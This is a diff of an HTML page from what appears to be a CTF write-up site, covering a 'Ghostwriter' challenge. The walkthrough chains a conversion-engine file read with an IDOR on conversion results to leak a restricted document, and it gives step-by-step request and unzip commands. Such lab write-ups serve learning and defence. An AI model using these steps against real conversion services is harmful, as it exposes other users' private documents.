@@ -11,11 +11,10 @@
 <div class="sidebar-backdrop" onclick="document.body.classList.remove('menu-open')"></div>
 <div class="app">
   <nav class="sidebar">
-    <h2>CTFS</h2>
-    <a class="nav-item" href="../../index.html"><span>Home</span></a>
-    <a class="nav-item" href="../../ctfs/index.html"><span>CTFS</span></a>
-    <a class="nav-item" href="../../ctfs/nitectf/index.html"><span>niteCTF</span></a>
-    <a class="nav-item active" href="../../ctfs/bsidectf/index.html"><span>BsideCtf</span></a>
+    <h2><a href="../../ctfs/index.html">CTFS</a></h2>
+    <a class="nav-item" href="../../index.html">Home</a>
+    <details class="nav-folder" open><summary><span class="folder"></span>CTFS</summary><div class="nav-children"><details class="nav-folder"><summary><span class="folder"></span><a class="folder-link" href="../../ctfs/nitectf/index.html">niteCTF</a></summary><div class="nav-children"><a class="nav-item" href="../../ctfs/nitectf/curator-bot.html">Curator Bot</a></div></details><details class="nav-folder" open><summary><span class="folder"></span><a class="folder-link" href="../../ctfs/bsidectf/index.html">BsideCtf</a></summary><div class="nav-children"><a class="nav-item active" href="../../ctfs/bsidectf/lfi-idor.html">LFI to IDOR</a><a class="nav-item" href="../../ctfs/bsidectf/ssti-query-params.html">SSTI filter bypass</a><a class="nav-item" href="../../ctfs/bsidectf/orderby-oracle.html">ORDER BY oracle</a><a class="nav-item" href="../../ctfs/bsidectf/prisma-oracle.html">Prisma filter oracle</a></div></details></div></details>
+    <details class="nav-folder"><summary><span class="folder"></span><a class="folder-link" href="../../htb/index.html">HTB</a></summary><div class="nav-children"><a class="nav-item" href="../../htb/trea-portal.html">Trea Portal</a><a class="nav-item" href="../../htb/secure-note.html">Secure Note</a></div></details>
   </nav>
   <div class="main">
     <div class="topbar">
@@ -26,8 +25,10 @@
 <p class="crumbs"><a href="../index.html">CTFS</a><span>/</span><a href="index.html">BsideCtf</a><span>/</span>Local file inclusion to IDOR</p>
 <h1 class="small">Local file inclusion to IDOR</h1>
 <p class="challenge">Ghostwriter — Restricted Document Disclosure via Conversion-Engine SSRF-style File Read</p>
-<a class="download" href="../files/ghostwriter.zip" download>ghostwriter.zip⬇</a>
+<a class="download" href="../files/ghostwriter.zip" download>ghostwriter.zip</a>
 
+<div class="tabs"><button type="button" class="tab active" data-tab="analysis">Analysis</button><button type="button" class="tab" data-tab="source">Source Code</button></div>
+<div class="panel" data-panel="analysis">
 <div class="part" style="border-left-color:#fcd34d">
 <h2>Summary</h2>
 <p>This challenge contains a Ghostwriter presentation tool that lets members upload ODP/PPTX decks and convert them between formats. The Document-level access control is implemented correctly everywhere a document is read directly (can't read any restricted document in any way). However, two separate, unrelated flaws combine to disclose a restricted document (<code>bureau-closed-session.odp</code>) that normal permission checks should have kept hidden:</p>
@@ -163,31 +164,31 @@
 
 <div class="step">
 <h3>2. Upload and convert</h3>
-<pre class="code">POST /api/documents          (your malicious pptx)
-POST /api/conversions        (document_id=..., target_format="odp")
-GET  /api/conversions/&lt;job_id&gt;        (poll until status: succeeded)
-GET  /api/conversions/&lt;job_id&gt;/result (download the output)</pre>
+<pre class="code"><span class="tok-k">POST</span> /api/documents          (your malicious pptx)
+<span class="tok-k">POST</span> /api/conversions        (<span class="tok-f">document_id</span>=..., <span class="tok-f">target_format</span>=<span class="tok-s">"odp"</span>)
+<span class="tok-k">GET</span>  /api/conversions/<span class="tok-v">&lt;job_id&gt;</span>        (poll until status: <span class="tok-s">succeeded</span>)
+<span class="tok-k">GET</span>  /api/conversions/<span class="tok-v">&lt;job_id&gt;</span>/result (download the output)</pre>
 </div>
 
 <div class="step">
 <h3>3. Extract the leaked log</h3>
-<pre class="code">unzip -l result.odp     # find the oddly-named entry, e.g. Media/conversion.log
-unzip -p result.odp Media/conversion.log</pre>
+<pre class="code"><span class="tok-k">unzip</span> <span class="tok-n">-l</span> result.odp     <span class="tok-c"># find the oddly-named entry, e.g. Media/conversion.log</span>
+<span class="tok-k">unzip</span> <span class="tok-n">-p</span> result.odp Media/conversion.log</pre>
 <p>Output contains lines like:</p>
-<pre class="code">[info] job=job_xxxxxxxxxxxx claimed requester=s.meziane@shellmates.club source=bureau-closed-session.odp odp-&gt;pptx</pre>
+<pre class="code">[info] <span class="tok-f">job</span>=job_xxxxxxxxxxxx claimed <span class="tok-f">requester</span>=s.meziane@shellmates.club <span class="tok-f">source</span>=bureau-closed-session.odp odp->pptx</pre>
 </div>
 
 <div class="step">
 <h3>4. Reuse the leaked job_id (bug #2)</h3>
-<pre class="code">GET /api/conversions/job_xxxxxxxxxxxx/result</pre>
+<pre class="code"><span class="tok-k">GET</span> /api/conversions/job_xxxxxxxxxxxx/result</pre>
 <p>This streams back the converted bureau-closed-session file directly — no ownership check stops it.</p>
 </div>
 
 <div class="step">
 <h3>5. Read the flag</h3>
-<pre class="code">unzip -p bureau-result.pptx (relevant slide XML)   # or odp content.xml</pre>
+<pre class="code"><span class="tok-k">unzip</span> <span class="tok-n">-p</span> bureau-result.pptx (relevant slide XML)   <span class="tok-c"># or odp content.xml</span></pre>
 <p>The flag is plaintext on the final "Document control" slide:</p>
-<pre class="code">Copy watermark: &lt;flag&gt;</pre>
+<pre class="code">Copy watermark: <span class="tok-v">&lt;flag&gt;</span></pre>
 </div>
 </div>
 
@@ -195,9 +196,16 @@ unzip -p result.odp Media/conversion.log</pre>
 <h2>Root cause, one paragraph</h2>
 <p>Authorization was enforced correctly at the document layer (<code>permissions_for()</code>, checked by every document route) but was never re-verified at two derived-resource layers: (a) the conversion engine's resource resolver, which trusts any path a presentation declares as long as it resolves somewhere under a shared root, and (b) the conversion-result endpoint, which checks workspace membership but not per-job ownership. Neither gap is visible from the document permission model alone — both live one layer below it.</p>
 </div>
-    </div>
+</div>
+<div class="panel" data-panel="source" hidden>
+<p class="src-info">53 files from the challenge source. Files marked <b class="dot"></b> are mentioned in the analysis.</p>
+<div class="explorer" data-source="lfi-idor"></div>
+</div>
+</div>
   </div>
 </div>
 <script src="../../assets/lights.js"></script>
+<script src="../source/lfi-idor.js"></script>
+<script src="../../assets/source.js"></script>
 </body>
 </html>
